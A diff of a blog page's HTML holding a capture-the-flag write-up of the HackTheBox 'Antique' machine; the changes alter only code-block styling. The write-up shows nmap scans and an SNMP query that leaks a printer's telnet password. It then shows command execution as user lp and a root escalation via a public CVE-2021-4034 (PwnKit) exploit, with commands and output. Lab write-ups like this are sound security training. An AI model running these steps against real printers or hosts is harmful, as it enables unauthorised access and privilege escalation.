@@ -145,7 +145,7 @@
 </ol>
 <h2 id="1-recon">1. Recon</h2>
 <p>As usual, we start with an Nmap scan to identify open ports and services.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> -oA scans/nmap-alltcp 10.10.11.107
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> -oA scans/nmap-alltcp 10.10.11.107
 </span></span><span style="display:flex;"><span>Starting Nmap 7.80 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2022-05-02 00:47 UTC
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.107
 </span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.097s latency<span style="color:#f92672">)</span>.
@@ -176,7 +176,7 @@
 </span></span><span style="display:flex;"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 </span></span><span style="display:flex;"><span>Nmap <span style="color:#66d9ef">done</span>: <span style="color:#ae81ff">1</span> IP address <span style="color:#f92672">(</span><span style="color:#ae81ff">1</span> host up<span style="color:#f92672">)</span> scanned in 166.19 seconds
 </span></span></code></pre></div><p>As we only have port 23 open, we can try to connect to it using <code>telnet</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ telnet 10.10.11.107
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ telnet 10.10.11.107
 </span></span><span style="display:flex;"><span>Trying 10.10.11.107...
 </span></span><span style="display:flex;"><span>Connected to 10.10.11.107.
 </span></span><span style="display:flex;"><span>Escape character is <span style="color:#e6db74">&#39;^]&#39;</span>.
@@ -185,7 +185,7 @@
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>Password:
 </span></span></code></pre></div><p>We try to log with some common credentials, but they dont work, so lets try to search for udp ports.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ sudo nmap -sU --top-ports <span style="color:#ae81ff">10</span> -sV 10.10.11.107
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ sudo nmap -sU --top-ports <span style="color:#ae81ff">10</span> -sV 10.10.11.107
 </span></span><span style="display:flex;"><span>Starting Nmap 7.80 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2022-05-02 10:22 UTC
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.107
 </span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.090s latency<span style="color:#f92672">)</span>.
@@ -206,14 +206,14 @@
 </span></span><span style="display:flex;"><span>Nmap <span style="color:#66d9ef">done</span>: <span style="color:#ae81ff">1</span> IP address <span style="color:#f92672">(</span><span style="color:#ae81ff">1</span> host up<span style="color:#f92672">)</span> scanned in 12.35 seconds
 </span></span></code></pre></div><p>We can see that we have an SNMP service running on port 161, so we can try to enumerate it.</p>
 <h2 id="2-snmp-enum">2. SNMP Enum</h2>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ snmpwalk -v 2c -c public 10.10.11.107
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ snmpwalk -v 2c -c public 10.10.11.107
 </span></span><span style="display:flex;"><span>iso.3.6.1.2.1 <span style="color:#f92672">=</span> STRING: <span style="color:#e6db74">&#34;HTB Printer&#34;</span>
 </span></span></code></pre></div><p>This is a printer, there are lots of blogs about printers and how to exploit them, so we can try to search for some exploits. <a href="https://www.irongeek.com/i.php?page=security/networkprinterhacking">Hacking Network Printers</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ snmpwalk -v 2c -c public 10.10.11.107 .1.3.6.1.4.1.11.2.3.9.1.1.13.0
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ snmpwalk -v 2c -c public 10.10.11.107 .1.3.6.1.4.1.11.2.3.9.1.1.13.0
 </span></span><span style="display:flex;"><span>iso.3.6.1.4.1.11.2.3.9.1.1.13.0 <span style="color:#f92672">=</span> BITS: <span style="color:#ae81ff">50</span> <span style="color:#ae81ff">40</span> <span style="color:#ae81ff">73</span> <span style="color:#ae81ff">73</span> <span style="color:#ae81ff">77</span> <span style="color:#ae81ff">30</span> <span style="color:#ae81ff">72</span> <span style="color:#ae81ff">64</span> <span style="color:#ae81ff">40</span> <span style="color:#ae81ff">31</span> <span style="color:#ae81ff">32</span> <span style="color:#ae81ff">33</span> <span style="color:#ae81ff">21</span> <span style="color:#ae81ff">21</span> <span style="color:#ae81ff">31</span> <span style="color:#ae81ff">32</span> 
 </span></span><span style="display:flex;"><span><span style="color:#ae81ff">33</span> <span style="color:#ae81ff">1</span> <span style="color:#ae81ff">3</span> <span style="color:#ae81ff">9</span> <span style="color:#ae81ff">17</span> <span style="color:#ae81ff">18</span> <span style="color:#ae81ff">19</span> <span style="color:#ae81ff">22</span> <span style="color:#ae81ff">23</span> <span style="color:#ae81ff">25</span> <span style="color:#ae81ff">26</span> <span style="color:#ae81ff">27</span> <span style="color:#ae81ff">30</span> <span style="color:#ae81ff">31</span> <span style="color:#ae81ff">33</span> <span style="color:#ae81ff">34</span> <span style="color:#ae81ff">35</span> <span style="color:#ae81ff">37</span> <span style="color:#ae81ff">38</span> <span style="color:#ae81ff">39</span> <span style="color:#ae81ff">42</span> <span style="color:#ae81ff">43</span> <span style="color:#ae81ff">49</span> <span style="color:#ae81ff">50</span> <span style="color:#ae81ff">51</span> <span style="color:#ae81ff">54</span> <span style="color:#ae81ff">57</span> <span style="color:#ae81ff">58</span> <span style="color:#ae81ff">61</span> <span style="color:#ae81ff">65</span> <span style="color:#ae81ff">74</span> <span style="color:#ae81ff">75</span> <span style="color:#ae81ff">79</span> <span style="color:#ae81ff">82</span> <span style="color:#ae81ff">83</span> <span style="color:#ae81ff">86</span> <span style="color:#ae81ff">90</span> <span style="color:#ae81ff">91</span> <span style="color:#ae81ff">94</span> <span style="color:#ae81ff">95</span> <span style="color:#ae81ff">98</span> <span style="color:#ae81ff">103</span> <span style="color:#ae81ff">106</span> <span style="color:#ae81ff">111</span> <span style="color:#ae81ff">114</span> <span style="color:#ae81ff">115</span> <span style="color:#ae81ff">119</span> <span style="color:#ae81ff">122</span> <span style="color:#ae81ff">123</span> <span style="color:#ae81ff">126</span> <span style="color:#ae81ff">130</span> <span style="color:#ae81ff">131</span> <span style="color:#ae81ff">134</span> <span style="color:#ae81ff">135</span> 
 </span></span></code></pre></div><p>Now, just convert the hex to ascii and use this password to login to the telnet service.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ telnet 10.10.11.107
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ telnet 10.10.11.107
 </span></span><span style="display:flex;"><span>Trying 10.10.11.107...
 </span></span><span style="display:flex;"><span>Connected to 10.10.11.107.
 </span></span><span style="display:flex;"><span>Escape character is <span style="color:#e6db74">&#39;^]&#39;</span>.
@@ -222,13 +222,13 @@
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>Password: xxxxxxxx
 </span></span></code></pre></div><p>Inside the printer shell, we can use exec to run commands in the same way as a bash shell.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>&gt; exec id
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>&gt; exec id
 </span></span><span style="display:flex;"><span>uid<span style="color:#f92672">=</span>7<span style="color:#f92672">(</span>lp<span style="color:#f92672">)</span> gid<span style="color:#f92672">=</span>7<span style="color:#f92672">(</span>lp<span style="color:#f92672">)</span> groups<span style="color:#f92672">=</span>7<span style="color:#f92672">(</span>lp<span style="color:#f92672">)</span>,19<span style="color:#f92672">(</span>lpadmin<span style="color:#f92672">)</span>
 </span></span></code></pre></div><p>So we just set up a reverse shell to get the user flag.</p>
 <p>We are logged in as <strong>lp</strong>, which can read the flag.</p>
 <h2 id="3-privilege-escalation">3. Privilege Escalation</h2>
 <p>If we run Linpeas, we can see that this kernel version is vunerable to polkit exploit.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>lp@antique:/dev/shm$ dpkg -s policykit-1
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>lp@antique:/dev/shm$ dpkg -s policykit-1
 </span></span><span style="display:flex;"><span>Package: policykit-1
 </span></span><span style="display:flex;"><span>Status: install ok installed
 </span></span><span style="display:flex;"><span>Priority: optional
@@ -253,7 +253,7 @@
 </span></span><span style="display:flex;"><span>Homepage: https://www.freedesktop.org/wiki/Software/polkit/
 </span></span><span style="display:flex;"><span>Original-Maintainer: Utopia Maintenance Team &lt;pkg-utopia-maintainers@lists.alioth.debian.org&gt;
 </span></span></code></pre></div><p>This can be exploited with <a href="https://github.com/joeammond/CVE-2021-4034">CVE-2021-4034</a>, so we can use this exploit to get root.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>lp@antique:/dev/shm$ python3 CVE-2021-4034.py
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>lp@antique:/dev/shm$ python3 CVE-2021-4034.py
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> Creating shared library <span style="color:#66d9ef">for</span> exploit code.
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> Calling execve<span style="color:#f92672">()</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># id</span>
